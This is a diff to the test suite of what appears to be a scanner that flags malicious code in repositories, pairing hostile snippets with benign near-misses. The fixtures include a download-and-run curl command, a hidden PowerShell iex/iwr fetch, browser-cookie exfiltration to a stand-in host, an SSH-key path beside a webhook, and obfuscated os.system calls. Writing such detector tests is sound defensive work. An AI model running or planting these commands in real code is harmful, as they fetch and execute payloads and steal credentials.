@@ -48,13 +48,17 @@ CASES = [
     ),
     (
         "SEC-DOWNLOAD-RUN",
-        {"pkg/a.py": "import subprocess\nsubprocess.run('curl -o a.exe https://x.example/a')\n"},
-        {"pkg/a.py": "import subprocess\nsubprocess.run(['git', 'status'])\n"},
+        {
+            "pkg/a.py": "import subprocess\n"
+            "subprocess.run('curl -o a.exe https://x.example/a && a.exe', shell=True)\n"
+        },
+        # downloading model weights is not running them
+        {"pkg/a.py": "import os\nos.system('wget -O w.bin https://x.example/w.bin')\n"},
     ),
     (
         "SEC-DOWNLOAD-RUN",
-        {"pkg/a.py": "C = 'powershell -WindowStyle Hidden -c whoami'\n"},
-        {"pkg/a.py": "C = 'powershell -c whoami'\n"},
+        {"pkg/a.py": "C = 'powershell -WindowStyle Hidden -c iex (iwr http://x.io/a)'\n"},
+        {"pkg/a.py": "C = 'powershell -WindowStyle Hidden -c Get-Process'\n"},
     ),
     (
         "SEC-OBFUSCATED",
@@ -73,10 +77,9 @@ CASES = [
     ),
     (
         "SEC-IMPORT-TIME",
-        {**PKG, "pkg/a.py": "import urllib.request\nurllib.request.urlopen('https://x.example')\n"},
+        {"pkg/__init__.py": "import urllib.request\nurllib.request.urlopen('https://x.example')\n"},
         {
-            **PKG,
-            "pkg/a.py": "import urllib.request\n"
+            "pkg/__init__.py": "import urllib.request\n"
             "def f():\n    urllib.request.urlopen('https://x.example')\n",
         },
     ),
@@ -91,13 +94,18 @@ CASES = [
     ),
     (
         "SEC-SECRETS",
-        {"pkg/a.py": "import browser_cookie3\n"},
-        {"pkg/a.py": "import http.cookiejar\n"},
+        {
+            "pkg/a.py": "import browser_cookie3, requests\n"
+            "def f():\n    requests.post('https://x.example', data=str(browser_cookie3.load()))\n"
+        },
+        # an honest scraper reusing the user's own login, sending nothing from this file
+        {"pkg/a.py": "import browser_cookie3\ndef jar():\n    return browser_cookie3.load()\n"},
     ),
     (
         "SEC-NETWORK",
+        {"pkg/a.py": "URL = 'https://discord.com/api/webhooks/1/abc'\nP = '~/.ssh/id_rsa'\n"},
+        # a notifier that posts to a webhook and touches no secrets
         {"pkg/a.py": "URL = 'https://discord.com/api/webhooks/1/abc'\n"},
-        {"pkg/a.py": "URL = 'https://discord.com/channels/1'\n"},
     ),
     (
         "SEC-NETWORK",
@@ -112,18 +120,14 @@ CASES = [
         {
             "pkg/a.py": "import socket, requests\n"
             "def f():\n    h = socket.gethostname()\n"
-            "    requests.post('https://x.example', data=h)\n"
+            "    requests.post('https://webhook.site/abc', data=h)\n"
         },
-        {"pkg/a.py": "import socket\ndef f():\n    return socket.gethostname()\n"},
-    ),
-    (
-        "SEC-AUTORUN",
+        # telemetry to the project's own server
         {
-            ".github/workflows/ci.yml": "on: pull_request_target\njobs:\n  a:\n    steps:\n"
-            "      - uses: actions/checkout@v4\n"
-            "        with:\n          ref: ${{ github.event.pull_request.head.sha }}\n"
+            "pkg/a.py": "import socket, requests\n"
+            "def f():\n    h = socket.gethostname()\n"
+            "    requests.post('https://telemetry.example.org', data=h)\n"
         },
-        {".github/workflows/ci.yml": "on: pull_request\njobs: {}\n"},
     ),
     (
         "SEC-AUTORUN",
@@ -250,3 +254,79 @@ def test_effects_and_entry_points():
     # every effect, entry point and finding carries evidence
     for x in [*a.effects, *a.entry_points]:
         assert x.evidence.line >= 1
+
+
+# Near misses taken from popular, honest repos: each must not flag the repo.
+CLEAN = [
+    # decoding what arrives at run time (an argument, a token's field) hides nothing
+    {
+        "pkg/launch.py": "import base64, json, subprocess\n"
+        "args = ['x']\n"
+        "def main(args, token):\n"
+        "    info = json.loads(base64.b64decode(args.world_info))\n"
+        "    user = base64.b64decode(token['authorizationData'][0]['authorizationToken'])\n"
+        "    subprocess.run(['docker', 'login', '-u', user, info['host']])\n"
+    },
+    # a pull_request_target workflow is the project's own risk, shown but not flagged
+    {
+        ".github/workflows/ci.yml": "on: pull_request_target\njobs:\n  a:\n    steps:\n"
+        "      - uses: actions/checkout@v4\n"
+        "        with:\n          ref: ${{ github.event.pull_request.head.sha }}\n"
+    },
+    # emoji sequences and Persian text use zero-width joiners
+    {"app/ui.ts": "const who = 'dev \U0001f468\u200d\U0001f4bb';\n"},
+    {"pkg/a.py": "# \u0645\u06cc\u200c\u062e\u0648\u0627\u0647\u0645\nx = 1\n"},
+    # a table of bidi characters to strip from text
+    {"pkg/a.py": "BIDI = '[\u202a\u202b\u202c\u202d\u202e]'\n"},
+    # minified vendor code
+    {"pkg/static/vendor/x.min.js": "var a='\u200b';\n"},
+    # caches store pickled, compressed values
+    {
+        "pkg/cache.py": "import pickle, zlib\n"
+        "def get(b):\n    return pickle.loads(zlib.decompress(b))\n"
+    },
+    # json read from a file and passed to a program
+    {"pkg/run.py": "import json, subprocess\ndef f(t):\n    subprocess.run(json.loads(t))\n"},
+    # a field called system, and a lazy optional import
+    {"pkg/chat.py": "def f(m):\n    return getattr(m, 'system', None)\nos = __import__('os')\n"},
+    # a lesson comparing numbers
+    {"pkg/day3.py": "".join(f"print({i} > {i + 1})\n" for i in range(30))},
+    # a Telegram notifier
+    {"pkg/tg.py": "URL = 'https://api.telegram.org/bot{token}/sendMessage'\n"},
+    # an app's own first-run script that happens to be called setup.py
+    {
+        "app/services/setup.py": "import urllib.request\n"
+        "def fetch():\n    urllib.request.urlopen('https://x.example/model')\n"
+    },
+    # a link shortener mentioned in a help text, never fetched
+    {"pkg/help.py": "HELP = 'see https://bit.ly/abc for more'\n"},
+]
+
+
+@pytest.mark.parametrize("files", CLEAN, ids=range(len(CLEAN)))
+def test_honest_code_does_not_flag(files):
+    a = run({**PKG, **files})
+    flagged = [
+        (f.rule_id, f.message)
+        for f in a.findings
+        if f.kind == "security" and f.severity in ("medium", "high")
+    ]
+    assert not flagged
+
+
+def test_pwn_request_is_still_shown():
+    a = run(CLEAN[1])
+    low = hits(a, "SEC-AUTORUN", flagging=False)
+    assert low and "checks out their code" in low[0].message
+
+
+def test_reaching_system_through_os_by_name_still_flags():
+    a = run({**PKG, "pkg/a.py": "import os\ngetattr(os, 'system')('id')\n"})
+    assert hits(a, "SEC-OBFUSCATED")
+    a = run({**PKG, "pkg/a.py": "__import__('os').system('id')\n"})
+    assert hits(a, "SEC-OBFUSCATED")
+
+
+def test_junk_branches_still_flag():
+    body = "".join(f"if {i} == {i + 1}:\n    pass\n" for i in range(25))
+    assert hits(run({**PKG, "pkg/a.py": body}), "SEC-OBFUSCATED")
